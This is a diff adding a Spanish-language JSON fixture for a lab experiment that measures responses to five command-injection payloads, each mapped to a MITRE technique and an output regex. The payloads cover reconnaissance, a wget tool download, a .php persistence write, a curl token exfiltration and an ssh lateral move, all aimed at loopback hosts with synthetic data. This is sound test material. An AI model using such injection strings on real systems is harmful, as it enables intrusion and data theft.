@@ -1,0 +1,95 @@
+{
+  "version": "c7-v1",
+  "fijado": "2026-12-14",
+  "nota": "Conjunto fijo de C7 (docs/sprint-1/cierre.md). Elegido de las reglas del catálogo v0 (C3) antes de experimentar. Una vez auditado y aprobado no se cambia: un cambio exige una versión nueva y repetir la línea de partida. Confinado por construcción: todos los destinos son de loopback dentro de lab-target y los datos son sintéticos.",
+  "repeticiones": 5,
+  "referencia": {
+    "descripcion": "Configuración de la línea de partida. medir_c7.py se detiene si el entorno no coincide.",
+    "ollama_version": "0.40.3",
+    "ollama_digest": "365c0bd3c000a25d28ddbf732fe1c6add414de7275464c4e4d1c3b5fcb5d8ad1",
+    "composicion_sha256": "b2f19d434e5d87755b28e1d6fe34bf015f7a48c5b426d9c316d7147b264e52c0"
+  },
+  "perfil": {
+    "descripcion": "Perfil simulado fijo para el criterio b. El nombre de equipo y la IP son inventados (IP del rango de documentación, RFC 5737). El usuario, el uid y el directorio coinciden con los del laboratorio real: no son secretos, pero tampoco son ficticios.",
+    "usuario": "www-data",
+    "uid": 33,
+    "gid": 33,
+    "nombre_equipo": "srv-web03",
+    "sistema": "Debian GNU/Linux 12 (bookworm)",
+    "directorio": "/var/www/html",
+    "ip": "192.0.2.10"
+  },
+  "cargas": [
+    {
+      "id": "P1",
+      "valor": "127.0.0.1;id",
+      "intencion_esperada": "reconocimiento",
+      "regla": "R02",
+      "tecnica": "T1033",
+      "forma_esperada": "Una línea con la forma uid=…(…) gid=…(…) [groups=…].",
+      "patron_a": "uid=\\d+\\([^)\\s]+\\)\\s+gid=\\d+\\([^)\\s]+\\)",
+      "prohibido_a": null,
+      "testigo": null,
+      "binario": "id",
+      "confinamiento": "Solo lectura; sin efecto observable ni red."
+    },
+    {
+      "id": "P2",
+      "valor": "127.0.0.1;wget http://127.0.0.1:9/herramienta.sh -O /tmp/arya-c7-descarga.sh",
+      "intencion_esperada": "descarga_herramientas",
+      "regla": "R11",
+      "tecnica": "T1105",
+      "forma_esperada": "Salida de wget: --fecha-- URL, Connecting to 127.0.0.1:9… y un error de conexión.",
+      "patron_a": "(?i)(--\\d{4}-\\d{2}-\\d{2}|connecting to |connection refused|failed:|wget: )",
+      "prohibido_a": null,
+      "testigo": "/tmp/arya-c7-descarga.sh",
+      "binario": "wget",
+      "confinamiento": "Destino en loopback (puerto 9) dentro de lab-target. wget -O crea el archivo aunque falle: el testigo es directo si wget está instalado."
+    },
+    {
+      "id": "P3",
+      "valor": "127.0.0.1;echo prueba >> /tmp/arya-c7-persistencia.php",
+      "intencion_esperada": "persistencia",
+      "regla": "R21",
+      "tecnica": "T1505.003",
+      "forma_esperada": "La redirección no imprime nada: solo la salida del ping, sin la palabra «prueba».",
+      "patron_a": "(?i)ping 127\\.0\\.0\\.1|bytes from 127\\.0\\.0\\.1|packets transmitted",
+      "prohibido_a": "prueba",
+      "testigo": "/tmp/arya-c7-persistencia.php",
+      "binario": "sh",
+      "confinamiento": "Escritura en /tmp de lab-target; la redirección la hace el shell: el testigo es siempre directo."
+    },
+    {
+      "id": "P4",
+      "valor": "127.0.0.1;curl -d token=c7-sintetico http://127.0.0.1:9/subir",
+      "intencion_esperada": "exfiltracion",
+      "regla": "R22",
+      "tecnica": "T1048",
+      "forma_esperada": "Error de curl al conectar (por ejemplo, curl: (7) Failed to connect to 127.0.0.1 port 9).",
+      "patron_a": "(?i)curl: \\(\\d+\\)|failed to connect|connection refused",
+      "prohibido_a": null,
+      "testigo": null,
+      "binario": "curl",
+      "confinamiento": "Dato sintético y destino en loopback (puerto 9) dentro de lab-target: aunque se ejecutara, nada sale del contenedor."
+    },
+    {
+      "id": "P5",
+      "valor": "127.0.0.1;ssh admin@127.0.0.2",
+      "intencion_esperada": "movimiento_lateral",
+      "regla": "R26",
+      "tecnica": "T1021.004",
+      "forma_esperada": "Salida de ssh: conexión rechazada, petición de contraseña o error de clave del host.",
+      "patron_a": "(?i)ssh: connect to host 127\\.0\\.0\\.2|password:|connection (timed out|refused)|host key verification failed|permission denied",
+      "prohibido_a": null,
+      "testigo": null,
+      "binario": "ssh",
+      "confinamiento": "Destino en loopback (127.0.0.2) dentro de lab-target: aunque se ejecutara, nada sale del contenedor."
+    }
+  ],
+  "inventario_tipos_minimos": ["equipo", "ip", "contenedor", "secreto"],
+  "confinamiento": {
+    "descripcion": "Destinos que deben estar cerrados dentro de lab-target antes de medir (OBS-61).",
+    "puertos_cerrados": [["127.0.0.1", 9], ["127.0.0.2", 22]]
+  },
+  "aportado_por_el_atacante": ["127.0.0.1", "127.0.0.2", "admin", "c7-sintetico"]
+}
